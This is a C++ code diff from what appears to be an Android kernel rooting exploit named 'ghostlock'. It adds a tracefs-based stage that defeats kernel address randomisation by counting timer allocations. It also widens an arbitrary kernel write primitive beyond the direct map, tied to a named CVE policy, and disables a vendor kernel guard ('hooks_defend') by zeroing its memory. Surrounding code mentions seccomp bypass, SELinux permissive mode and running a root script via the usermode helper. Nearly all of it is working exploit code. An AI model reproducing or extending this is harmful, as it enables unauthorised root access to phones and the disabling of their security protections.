+                pr_error("trace slide: static site overflows\n");
+                return StageResult::Failed;
+            }
+            const uintptr_t static_site =
+                    link_base + static_cast<uintptr_t>(leak->offset);
+
+            struct trace_slide_scope ts;
+            trace_slide_scope_begin(&ts);
+            auto tracefs_restore = support::make_scope_exit([&ts]() noexcept {
+                if (trace_slide_scope_end(&ts) != 0) {
+                    pr_warning("trace slide: tracefs restore failed errno=%d\n",
+                               errno);
+                }
+            });
+            if (trace_slide_tracing_on(0) != 0) {
+                pr_warning("trace slide: tracing_on=0 failed errno=%d\n", errno);
+                return StageResult::Failed;
+            }
+            int buffer_rc = 0;
+            const unsigned long kb = trace_slide_scope_buffer(
+                    &ts, TRACE_SLIDE_DEFAULT_KB, &buffer_rc);
+            if (kb < 1024) {
+                pr_warning("trace slide: buffer_size_kb not expanded (write=%s "
+                           "readback=%lu)\n",
+                           buffer_rc != 0 ? "failed" : "ok", kb);
+            }
+            if (trace_slide_clear() != 0) {
+                pr_warning("trace slide: trace clear failed errno=%d\n", errno);
+            }
+            if (trace_slide_scope_enable(&ts, TRACE_KMEM_CACHE_ALLOC) != 0) {
+                pr_warning("trace slide: kmem event enable failed errno=%d\n",
+                           errno);
+                return StageResult::Failed;
+            }
+            /* The enable_event trigger clears the target's soft-disable bit
+             * only when its own rss_stat event fires.  timer_create() only
+             * allocates kernel slab objects, so an idle process may generate
+             * no rss_stat event at all; fault a small anonymous mapping while
+             * tracing is on, then discard the priming records. */
+            if (trace_slide_tracing_on(1) != 0) {
+                pr_warning("trace slide: tracing_on=1 (prime) failed errno=%d\n",
+                           errno);
+                return StageResult::Failed;
+            }
+            if (trace_slide_prime_event() != 0) {
+                pr_warning("trace slide: rss_stat prime failed errno=%d\n",
+                           errno);
+                return StageResult::Failed;
+            }
+            if (trace_slide_tracing_on(0) != 0) {
+                pr_warning("trace slide: tracing_on=0 (prime) failed errno=%d\n",
+                           errno);
+                return StageResult::Failed;
+            }
+            if (trace_slide_clear() != 0) {
+                pr_warning("trace slide: trace clear after prime failed errno=%d\n",
+                           errno);
+            }
+            const int d0 = sched_getcpu();
+            trace_slide_drain_cpu(d0);
+            if (trace_slide_tracing_on(1) != 0) {
+                pr_warning("trace slide: tracing_on=1 failed errno=%d\n", errno);
+                return StageResult::Failed;
+            }
+            constexpr int kBurst = 512;
+            const int made = trace_slide_timer_burst(kBurst);
+            usleep(3000);
+            const int d1 = sched_getcpu();
+            if (trace_slide_tracing_on(0) != 0) {
+                pr_warning("trace slide: tracing_on=0 (stop) failed errno=%d\n",
+                           errno);
+                return StageResult::Failed;
+            }
+            constexpr size_t kRawCap = 32u << 20;
+            constexpr size_t kFirstCap = 24u << 20;
+            std::vector<unsigned char> raw(kRawCap);
+            long n = trace_slide_read_cpu(d0, raw.data(), kFirstCap);
+            if (n < 0) n = 0;
+            if (d1 != d0 && static_cast<size_t>(n) < kRawCap) {
+                const long n2 = trace_slide_read_cpu(
+                        d1, raw.data() + static_cast<size_t>(n),
+                        kRawCap - static_cast<size_t>(n));
+                if (n2 > 0) n += n2;
+            }
+            (void) trace_slide_scope_release(&ts, TRACE_KMEM_CACHE_ALLOC);
+            if (n <= 0) {
+                pr_warning("trace slide: trace empty (made=%d d0=%d d1=%d)\n",
+                           made, d0, d1);
+                return StageResult::Failed;
+            }
+            struct timer_slide_bucket buckets[TIMER_SLIDE_MAX_BUCKETS] = {};
+            int nb = 0, overflow = 0;
+            (void) trace_slide_scan_sites(
+                    raw.data(), static_cast<size_t>(n),
+                    static_cast<int>(getpid()),
+                    static_cast<uint64_t>(static_site), nullptr, 0, 1,
+                    buckets, TIMER_SLIDE_MAX_BUCKETS, &nb, &overflow);
+            unsigned long long slide = 0;
+            int win = 0, second = 0;
+            const enum timer_slide_result picked = timer_slide_pick_allow_zero(
+                    static_cast<uint64_t>(static_site), made, buckets, nb,
+                    overflow, &slide, &win, &second);
+            if (picked != TIMER_SLIDE_OK) {
+                pr_warning("trace slide: vote failed reason=%s buckets=%d "
+                           "made=%d\n",
+                           timer_slide_result_name(picked), nb, made);
+                for (int k = 0; k < nb; k++) {
+                    pr_warning("trace slide: bucket[%d] site=0x%llx count=%d\n",
+                               k,
+                               static_cast<unsigned long long>(buckets[k].site),
+                               buckets[k].count);
+                }
+                return StageResult::Failed;
+            }
+            if (slide > std::numeric_limits<uint64_t>::max() -
+                                 static_cast<uint64_t>(static_site)) {
+                pr_warning("trace slide: winning site overflows\n");
+                return StageResult::Failed;
+            }
+            const uint64_t site = static_cast<uint64_t>(static_site) + slide;
+            uint64_t text_slide = 0, phys_slide = 0;
+            if (trace_slide_compute(
+                        site, static_cast<uint64_t>(link_base), leak->offset,
+                        session.addresses.phys_load(), &text_slide,
+                        &phys_slide) != 0) {
+                pr_warning("trace slide: computed slide fails the invariant "
+                           "site=0x%llx\n",
+                           static_cast<unsigned long long>(site));
+                return StageResult::Failed;
+            }
+            session.addresses.set_runtime_slide(phys_slide, text_slide);
+            pr_info("trace slide: kind=kmem_timer_create site=0x%llx count=%d "
+                    "slide=0x%llx phys=0x%llx\n",
+                    static_cast<unsigned long long>(site), win,
+                    static_cast<unsigned long long>(text_slide),
+                    static_cast<unsigned long long>(phys_slide));
+            pr_info("trace slide: committed init_cred image=0x%016zx "
+                    "alias=0x%016zx\n",
+                    static_cast<size_t>(session.addresses.init_cred_image_addr()),
+                    static_cast<size_t>(session.addresses.data_alias(
+                            session.addresses.init_cred_image_addr())));
+            return StageResult::Continue;
+        }
     } // namespace
 
     /* Stage: process setup and profile installation. */
@@ -2506,7 +3248,7 @@ namespace ghostlock::session::backend {
         pr_info("=== %s === target=0x%016zx mode=%d leaf=%d\n", desc,
                 request.target, static_cast<int32_t>(request.mode),
                 !request.preserve_child);
-        if (!attack::in_direct_map(request.target)) {
+        if (!attack::in_direct_map(request.target) && !request.non_direct_map) {
             pr_warning("  target is outside the direct map, not writing\n");
             return 0;
         }
@@ -2694,6 +3436,14 @@ namespace ghostlock::session::backend {
             case StageResult::Continue:
                 break;
         }
+        switch (trace_slide_stage(session)) {
+            case StageResult::Failed:
+                return StageResult::Failed;
+            case StageResult::Done:
+                return StageResult::Done;
+            case StageResult::Continue:
+                break;
+        }
         switch (w1<M>(session)) {
             case StageResult::Failed:
                 return StageResult::Failed;
@@ -2712,13 +3462,41 @@ namespace ghostlock::session::backend {
             pr_success("W1-only: SELinux permissive; credential stages and handoff skipped\n");
             return StageResult::Done;
         }
+        /* vivo hooks_defend neutralisation is a common parent-side gate before
+         * endgame selection.  Auto checks /proc/modules and the guard's sysfs
+         * attributes once in the shell-domain parent; On forces the stage; Off
+         * skips it.  The rooted victim child supplies the BPF/BTF discovery
+         * half after W3, and M supplies the route write primitive. */
+        const config::GuardNeutraliseMode guard_mode =
+                config::runtime_config_snapshot().guard_neutralise;
+        const bool guard_auto = guard_mode == config::GuardNeutraliseMode::Auto;
+        const int guard_resolve = guard_stage_parent_resolve(
+                static_cast<int>(guard_mode), "hooks_defend", "ghostlock",
+                [](void *, const char *line) {
+                    pr_info("[guard] %s\n", line);
+                },
+                nullptr);
+        if (guard_resolve < 0) return StageResult::Failed;
+        const bool guard_required = guard_resolve > 0;
+
         /* KDP profiles (and test profiles generated with --umh) take the
          * helper stage instead of W2+W3. The stage runs the root script through
-         * the kernel's own usermode helper; there is no victim to hand off. */
+         * the kernel's own usermode helper; there is no victim to hand off.
+         * That endgame has no rooted guard agent, so an active guard selects
+         * the W2+W3 endgame instead of silently skipping neutralisation. */
         if (session.profile.has_umh()) {
-            pr_info("umh stage: profile carries the KDP-safe facts; credential stages "
-                    "skipped\n");
-            return umh_stage<M>(session, chain);
+            if (guard_required) {
+                pr_warning("[guard] guard active: UMH endgame has no rooted "
+                           "guard agent; using the W2+W3 endgame\n");
+            } else {
+                pr_info("umh stage: profile carries the KDP-safe facts; credential stages "
+                        "skipped\n");
+                if (auto pipe_result = umh_stage_pipe<M>(session, chain)) {
+                    return *pipe_result;
+                }
+                pr_info("umh stage: pipe carrier unavailable; using the legacy carrier\n");
+                return umh_stage<M>(session, chain);
+            }
         }
 
         /* Before the first root of this run: make the cred it points at
@@ -2750,6 +3528,52 @@ namespace ghostlock::session::backend {
         if (!chain.seccomp_ok) {
             pr_warning("W3 seccomp bypass failed after %u chain rounds; ksud late-load will likely stay blocked\n",
                        chain_rounds);
+        }
+        /* vivo hooks_defend neutralisation through the shared guard driver:
+         * the rooted child (after W3 cleared seccomp) discovers the targets
+         * through BTF+BPF, and the parent's route primitive writes the zeros.
+         * The parent gate above already resolved Auto/On/Off and chose this
+         * endgame when the guard is active; the child still rechecks the
+         * arming in Auto mode with full capabilities/permissive SELinux. */
+        if (guard_required) {
+            victim::VictimContext &pipes = session.victim;
+            const char cmd = guard_auto ? 'A' : 'N';
+            if (write(pipes.cmd_write.get(), &cmd, 1) != 1) {
+                pr_warning("[guard] child command write failed errno=%d\n", errno);
+                return StageResult::Failed;
+            }
+            struct guard_driver_parent_config pc;
+            memset(&pc, 0, sizeof pc);
+            if (decoded.offsets.kptr_restrict) {
+                const auto link = static_cast<uintptr_t>(
+                        kernel::KIMAGE_TEXT_BASE +
+                        static_cast<uintptr_t>(decoded.offsets.kptr_restrict));
+                pc.kptr_restrict = static_cast<uint64_t>(
+                        session.addresses.data_alias(link));
+                pc.kptr_direct = 1;
+            }
+            pc.log = [](void *opaque, const char *line) {
+                (void) opaque;
+                pr_info("[guard] %s\n", line);
+            };
+            struct kernel_write_primitive prim;
+            prim.ctx = &session;
+            prim.write_zero = [](void *ctx, uint64_t addr, const char *what) -> int {
+                auto *s = static_cast<ExploitSession *>(ctx);
+                memory::WriteRequest request = memory::WriteRequest::make(
+                        static_cast<uintptr_t>(addr), memory::WriteMode::Zero, 1);
+                request.non_direct_map = true;
+                return Cve2026_43499Policy::template attack_write<M>(
+                               *s, request, what)
+                           ? 0
+                           : -1;
+            };
+            pr_info("[guard] parent handshake start\n");
+            const int grc = guard_driver_parent_run(
+                    pipes.uid_read.get(), pipes.cmd_write.get(), &pc, &prim);
+            pr_info("[guard] parent handshake rc=%d\n", grc);
+            if (grc != 0)
+                return StageResult::Failed;
         }
         /* The frontend handoff step finishes the run. */
         return StageResult::Continue;
